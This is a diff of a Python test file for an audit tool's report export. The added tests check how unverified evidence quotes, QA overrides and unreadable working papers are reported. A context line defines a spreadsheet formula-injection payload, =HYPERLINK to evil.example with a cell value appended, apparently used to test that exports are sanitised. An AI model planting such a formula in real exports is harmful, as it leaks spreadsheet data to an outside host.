@@ -5,6 +5,7 @@ import json
 import os
 import sys
 import uuid
+from pathlib import Path
 from typing import Any
 
 import pytest
@@ -17,6 +18,7 @@ from flow_builders import (  # type: ignore[import-not-found]
     make_papers,
     make_racm,
     make_report,
+    make_verified_papers,
 )
 
 from api.exports import (
@@ -29,12 +31,14 @@ from api.job_store import get_flow, remove_flow, set_flow
 from swarm import session_manager
 from swarm.audit_flow import AuditFlow
 from swarm.demo import demo_final_report
+from swarm.evidence import EvidenceAssuranceProtocol
 from swarm.schema import WorkingPaperSchema
 from swarm.state.repository import FlowRepository
 from swarm.trail import append_entry, artifact_digest
 
 AUTH = {"Authorization": "Bearer test-token"}
 XLSX = "application/vnd.openxmlformats-officedocument.spreadsheetml.sheet"
+UNVERIFIED_QUOTES = "## Evidence Quotes Not Verified or Accepted by Override"
 EVIL = '=HYPERLINK("http://evil.example/?"&A1,"click")'
 
 
@@ -268,6 +272,57 @@ class TestReportExport:
         sid = _session("QA_REJECTED_PHASE_3", report=make_report())
         body = client.get(f"/api/sessions/{sid}/export/report.md", headers=AUTH).text
         assert "DRAFT REJECTED BY QA" in body
+
+    def test_unverified_quotes_have_one_line_per_control(self, client):
+        papers = make_verified_papers()
+        sid = _session(
+            "QA_REJECTED_PHASE_2",
+            racm=make_racm(),
+            papers=papers,
+            report=make_report(),
+        )
+
+        def lines() -> list[str]:
+            r = client.get(f"/api/sessions/{sid}/export/report.md", headers=AUTH)
+            assert r.status_code == 200
+            if UNVERIFIED_QUOTES not in r.text:
+                return []
+            section = r.text.split(UNVERIFIED_QUOTES)[1].split("\n## ")[0]
+            return [line for line in section.splitlines() if line.startswith("- ")]
+
+        assert lines() == []
+        record = Path(EvidenceAssuranceProtocol._evidence_dir()) / (
+            papers.findings[0].vault_id_reference + ".json"
+        )
+        away = record.rename(record.with_suffix(".away"))
+        missing = "the evidence quote is missing or does not verify in the vault"
+        assert lines() == [f"- **CTRL-01** — {missing}."]
+
+        flow = get_flow(sid)
+        assert flow is not None
+        flow.override_qa_rejection(2, "sam", "Seen on screen with the owner.")
+        assert lines() == [
+            f"- **CTRL-01** — {missing}; it was accepted by QA override "
+            "(see Approval Trail)."
+        ]
+
+        away.rename(record)
+        (line,) = lines()
+        assert "did not verify when the fieldwork was accepted by QA override" in line
+        assert "it verifies now" in line
+
+    def test_unreadable_papers_are_not_passed_over(self, client):
+        sid = _session("COMPLETED", racm=make_racm(), report=make_report(), cache=False)
+        data = session_manager.get_session(sid)
+        assert data is not None
+        snapshot = data["state_snapshot"]
+        snapshot["working_papers"] = {"findings": "not a list"}
+        session_manager.update_session(sid, state_snapshot=snapshot)
+        body = client.get(f"/api/sessions/{sid}/export/report.md", headers=AUTH).text
+        assert (
+            f"{UNVERIFIED_QUOTES}\n\nThe working papers could not be read, so no "
+            "evidence quote was checked.\n" in body
+        )
 
     def test_404_without_report(self, client):
         sid = _session("WAITING_HUMAN_GATE_2", papers=make_papers())
